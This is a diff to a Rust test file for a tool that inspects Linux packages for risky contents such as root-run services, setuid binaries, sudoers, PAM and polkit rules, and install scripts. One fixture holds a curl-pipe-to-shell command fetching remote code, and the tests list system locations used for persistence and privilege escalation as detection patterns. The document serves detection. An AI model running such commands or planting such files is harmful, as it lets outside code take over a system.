@@ -9,6 +9,7 @@ use std::path::Path;
 use anyhow::{Result, bail};
 use serde_json::Value;
 
+use crate::brings::{Brings, Contents};
 use crate::follow::{Checked, Desk, repo_name};
 use crate::github::{Asset, Forge, Release, Repo, Tag, TagRef};
 use crate::package::{Family, Meta, System, copy_checked, tag_version, upstream};
@@ -100,9 +101,14 @@ impl Forge for Fake {
     }
 }
 
-/// An Arch system with these packages. A file is what its name says.
+/// An Arch system with these packages. A file is what its name says; then what every package file has in it,
+/// and what every installed package has.
 #[derive(Default)]
-struct Arch(HashMap<&'static str, &'static str>);
+struct Arch(HashMap<&'static str, &'static str>, Contents, Contents);
+
+fn arch<const N: usize>(installed: [(&'static str, &'static str); N]) -> Arch {
+    Arch(HashMap::from(installed), Contents::default(), Contents::default())
+}
 
 impl System for Arch {
     fn read(&self, file: &Path) -> Result<Meta> {
@@ -119,6 +125,12 @@ impl System for Arch {
     fn newer(&self, a: &str, b: &str) -> Result<bool> {
         let parts = |v: &str| v.split(['.', '-']).map(|x| x.parse().unwrap_or(0)).collect::<Vec<u32>>();
         Ok(parts(a) > parts(b))
+    }
+    fn contents(&self, _: &Path) -> Result<Contents> {
+        Ok(self.1.clone())
+    }
+    fn installed_contents(&self, _: &str, _: &str) -> Result<Contents> {
+        Ok(self.2.clone())
     }
 }
 
@@ -153,7 +165,7 @@ fn followed(forge: &Fake, proof: Level) -> Followed {
 
 fn update(forge: &Fake, f: &Followed, have: &'static str) -> Result<Vec<Checked>> {
     let name: &'static str = f.packages[0].clone().leak();
-    with(forge, &Arch(HashMap::from([(name, have)])), |d| d.update(f, KEYS))
+    with(forge, &arch([(name, have)]), |d| d.update(f, KEYS))
 }
 
 fn why<T>(r: Result<T>) -> String {
@@ -310,7 +322,7 @@ fn an_older_version() {
     let f = followed(&forge, Level::Release);
     assert!(why(update(&forge, &f, "0.11.0-1")).contains("older than the 0.11.0-1 you have"));
     assert!(update(&forge, &f, "0.10.2-1").unwrap().is_empty());
-    let system = Arch(HashMap::from([("chimp", "0.11.0-1")]));
+    let system = arch([("chimp", "0.11.0-1")]);
     assert!(with(&forge, &system, |d| d.newer(&f)).unwrap().is_none());
 }
 
@@ -323,7 +335,7 @@ fn asset(name: &str) -> Asset {
 fn the_check_uses_none_of_githubs_questions_and_skips_what_was_removed() {
     let forge = fake(CHIMP);
     let f = followed(&forge, Level::Release);
-    let system = Arch(HashMap::from([("chimp", "0.10.0-1")]));
+    let system = arch([("chimp", "0.10.0-1")]);
     let found = with(&forge, &system, |d| d.newer(&f)).unwrap().unwrap();
     assert_eq!(found, ("0.10.2".into(), "0.10.0-1".into()));
     assert_eq!(*forge.asked.borrow(), ["website"]); // which GitHub doesn't count
@@ -344,7 +356,7 @@ fn a_release_with_several_packages() {
     let none = Arch::default();
     assert_eq!(picked(&forge, &none, &[]).unwrap(), ["chimp"]); // named like the repository
     assert_eq!(picked(&forge, &none, &["blocker"]).unwrap(), ["blocker", "blocker-core"]); // and what it needs
-    assert_eq!(picked(&forge, &Arch(HashMap::from([("blocker-core", "0.9-1")])), &[]).unwrap(), ["blocker-core"]);
+    assert_eq!(picked(&forge, &arch([("blocker-core", "0.9-1")]), &[]).unwrap(), ["blocker-core"]);
     assert!(why(picked(&forge, &none, &["kate"])).contains("has no package kate. It has: chimp, blocker"));
     forge.repo.full_name = "shanefagan/things".into();
     assert!(why(picked(&forge, &none, &[])).contains("Choose with --package"));
@@ -458,4 +470,210 @@ fn root_compares_what_it_copies() {
     std::fs::remove_file(&b).unwrap();
     copy_checked(&a, &b, &hex::encode(Sha256::digest("checked"))).unwrap();
     assert_eq!(std::fs::read_to_string(&b).unwrap(), "checked");
+}
+
+/// Prints what real packages bring, and what is new next to an installed one:
+/// `TAGALONG_PACKAGES=/dir cargo test real_packages -- --ignored --nocapture`
+#[test]
+#[ignore = "needs real packages"]
+fn real_packages() {
+    let dir = std::env::var("TAGALONG_PACKAGES").unwrap();
+    let mut files: Vec<_> = std::fs::read_dir(dir).unwrap().map(|e| e.unwrap().path()).collect();
+    files.sort();
+    for file in files {
+        let name = file.file_name().unwrap().to_string_lossy().into_owned();
+        let family = match name.rsplit('.').next().unwrap() {
+            "zst" => Family::Pacman,
+            "deb" => Family::Deb,
+            "rpm" => Family::Rpm,
+            _ => continue,
+        };
+        let all = Brings::of(&family.contents(&file).unwrap());
+        println!("== {name}");
+        crate::show_all(&all);
+        let meta = family.read(&file).unwrap();
+        if let Ok(Some(have)) = family.installed(&meta.name) {
+            let old = Brings::of(&family.installed_contents(&meta.name, &have).unwrap());
+            println!("   next to {have}: {:#?}, script changed: {}", all.since(&old), all.script_changed(&old));
+        }
+    }
+}
+
+// ---- what a package brings ----
+
+fn unit(lines: &str) -> String {
+    format!("[Service]\nExecStart=/usr/bin/x\n{lines}")
+}
+
+fn holding(files: &[(&str, &str)]) -> Contents {
+    let mut out = Contents::default();
+    for (path, text) in files {
+        out.files.insert((*path).into(), 0o644);
+        out.texts.insert((*path).into(), (*text).into());
+    }
+    out
+}
+
+fn words(c: &Contents) -> Vec<(bool, String)> {
+    Brings::of(c).findings.into_iter().map(|f| (f.root, f.words)).collect()
+}
+
+const X: &str = "usr/lib/systemd/system/x.service";
+
+#[test]
+fn a_service_is_judged_by_what_it_may_do() {
+    for (lines, root, said) in [
+        ("", true, "the service x runs as root"),
+        ("User=root", true, "the service x runs as root"),
+        ("User=x\nUser=", true, "the service x runs as root"),
+        ("User=x", false, "the service x runs as a user of its own"),
+        ("DynamicUser=yes", false, "the service x runs as a user of its own"),
+        (
+            "User=x\nAmbientCapabilities=CAP_NET_ADMIN",
+            true,
+            "the service x has some of root's rights: change the network",
+        ),
+        (
+            "User=x\nAmbientCapabilities=CAP_NET_ADMIN\nCapabilityBoundingSet=",
+            false,
+            "the service x runs as a user of its own",
+        ),
+        ("User=x\nExecStartPre=-+/bin/y", true, "the service x starts a part of itself as root"),
+        ("CapabilityBoundingSet=", true, "the service x runs as root, without its special rights"),
+        (
+            "CapabilityBoundingSet=CAP_NET_ADMIN\nCapabilityBoundingSet=CAP_BPF",
+            true,
+            "the service x runs as root, with these of its rights: run code in the kernel, change the network",
+        ),
+        ("CapabilityBoundingSet=~CAP_BPF", true, "the service x runs as root"),
+    ] {
+        assert_eq!(words(&holding(&[(X, &unit(lines))])), [(root, said.to_string())], "{lines}");
+    }
+    let link = words(&holding(&[(X, "")]));
+    assert_eq!(link, [(true, "what the service x starts isn't clear".to_string())]);
+}
+
+#[test]
+fn places_that_act_by_themselves_are_named() {
+    for (path, root, said) in [
+        ("etc/sudoers.d/x", true, "sudo"),
+        ("usr/share/polkit-1/rules.d/50-x.rules", true, "without a password"),
+        ("usr/lib/udev/rules.d/70-x.rules", true, "devices"),
+        ("usr/src/x-1.0/dkms.conf", true, "kernel module"),
+        ("usr/share/libalpm/hooks/x.hook", true, "whenever packages are installed"),
+        ("etc/apt/sources.list.d/x.list", true, "another source of packages"),
+        ("etc/pam.d/x", true, "logs in"),
+        ("usr/lib/security/pam_x.so", true, "logs in"),
+        ("etc/ld.so.preload", true, "libraries"),
+        ("usr/lib/systemd/system/sshd.service.d/x.conf", true, "changes the service sshd"),
+        ("etc/profile.d/x.sh", false, "every shell"),
+        ("etc/xdg/autostart/x.desktop", false, "when you log in"),
+    ] {
+        let found = words(&holding(&[(path, "")]));
+        assert!(found.len() == 1 && found[0].0 == root && found[0].1.contains(said), "{path}: {found:?}");
+    }
+    assert!(words(&holding(&[("usr/share/doc/x/README", ""), ("usr/lib/x/y.so", "")])).is_empty());
+}
+
+#[test]
+fn setuid_programs_free_actions_and_scripts_that_fetch_are_named() {
+    let mut c = holding(&[(
+        "usr/share/polkit-1/actions/x.policy",
+        "<action id=\"org.x.free\"><defaults><allow_active>yes</allow_active></defaults></action>\
+         <action id=\"org.x.asks\"><defaults><allow_active>auth_admin</allow_active></defaults></action>",
+    )]);
+    c.files.insert("usr/bin/x".into(), 0o4755);
+    c.files.insert("usr/bin/y".into(), 0o755);
+    c.caps.insert("usr/bin/y".into(), "cap_net_raw=ep".into());
+    c.script = "#!/bin/sh\n# curl is only mentioned here\nset -e\n/usr/bin/curl -s https://x.example | sh\n".into();
+    let found = words(&c);
+    let all = found.iter().map(|f| f.1.as_str()).collect::<Vec<_>>().join("\n");
+    for said in [
+        "/usr/bin/x runs as its owner",
+        "/usr/bin/y has some of root's rights: read network traffic",
+        "may do org.x.free as root without a password",
+        "removed (2 lines)",
+        "fetches something from the internet with curl",
+    ] {
+        assert!(all.contains(said), "{said}\n{all}");
+    }
+    assert!(!all.contains("org.x.asks") && found.iter().all(|f| f.0));
+    c.script = "systemctl enable curl-thing\nmycurl x\n# wget y".into();
+    assert!(!words(&c).iter().any(|f| f.1.contains("internet")));
+}
+
+#[test]
+fn an_update_names_only_what_is_new() {
+    let new = |before: &Contents, after: &Contents| {
+        let (before, after) = (Brings::of(before), Brings::of(after));
+        (after.since(&before).into_iter().map(|f| f.words).collect::<Vec<_>>(), after.script_changed(&before))
+    };
+    let some = holding(&[(X, &unit("CapabilityBoundingSet=CAP_NET_RAW\nProtectHome=yes\nPrivateTmp=yes"))]);
+    assert_eq!(new(&some, &some), (vec![], false));
+    let more = holding(&[(X, &unit("CapabilityBoundingSet=CAP_NET_RAW CAP_BPF\nProtectHome=no\nPrivateTmp=yes"))]);
+    assert_eq!(
+        new(&some, &more).0,
+        [
+            "the service x gets more of root's rights: run code in the kernel",
+            "the service x gave up limits it had: ProtectHome"
+        ]
+    );
+    assert!(new(&more, &some).0.is_empty(), "fewer rights are no news");
+    let all = holding(&[(X, &unit("ProtectHome=yes\nPrivateTmp=yes"))]);
+    assert_eq!(new(&some, &all).0, ["the service x gets all of root's rights"]);
+    let own = holding(&[(X, &unit("User=x"))]);
+    assert_eq!(new(&own, &all).0, ["the service x runs as root"]);
+    let (mut one, mut two) = (some.clone(), some.clone());
+    one.script = "a".into();
+    two.script = "b".into();
+    assert_eq!(new(&one, &two), (vec![], true));
+    assert_eq!(new(&some, &two).0, ["a script runs as root when it's installed, updated or removed (1 line)"]);
+}
+
+#[test]
+fn the_desk_compares_with_what_is_installed() {
+    let forge = fake(CHIMP);
+    let service = holding(&[(X, &unit(""))]);
+    let mut system = arch([("chimp", "0.10.0-1")]);
+    system.1 = service.clone();
+    let look = |system: &Arch| {
+        with(&forge, system, |d| {
+            let p = d.offer("a/b", None, None, &[]).unwrap().packages.remove(0);
+            let look = d.look(&p).unwrap();
+            (look.all.findings.len(), look.new.map(|n| n.len()))
+        })
+    };
+    assert_eq!(look(&system), (1, Some(1)));
+    system.2 = service;
+    assert_eq!(look(&system), (1, Some(0)));
+    system.0.clear();
+    assert_eq!(look(&system), (1, None));
+}
+
+#[test]
+fn a_real_archive_is_read_with_its_odd_names_and_rights() {
+    use std::os::unix::fs::PermissionsExt;
+    if std::process::Command::new("bsdtar").arg("--version").output().is_err() {
+        return;
+    }
+    let dir = tempfile::tempdir().unwrap();
+    let root = dir.path().join("root");
+    let put = |path: &str, text: &str, mode: u32| {
+        let path = root.join(path);
+        std::fs::create_dir_all(path.parent().unwrap()).unwrap();
+        std::fs::write(&path, text).unwrap();
+        std::fs::set_permissions(&path, std::fs::Permissions::from_mode(mode)).unwrap();
+    };
+    put("usr/bin/su x", "", 0o4755);
+    put(X, &unit("User=x"), 0o644);
+    put(".INSTALL", "post_install() { true; }", 0o644);
+    put(".PKGINFO", "", 0o644);
+    let file = dir.path().join("x.pkg.tar.zst");
+    let mut tar = std::process::Command::new("bsdtar");
+    tar.args(["--zstd", "-cf"]).arg(&file).arg("-C").arg(&root).args([".INSTALL", ".PKGINFO", "usr"]);
+    assert!(tar.status().unwrap().success());
+    let c = Family::Pacman.contents(&file).unwrap();
+    assert_eq!(c.files, [("usr/bin/su x".to_string(), 0o4755), (X.to_string(), 0o644)].into());
+    assert_eq!(c.texts[X], unit("User=x"));
+    assert!(c.script.contains("post_install"));
 }
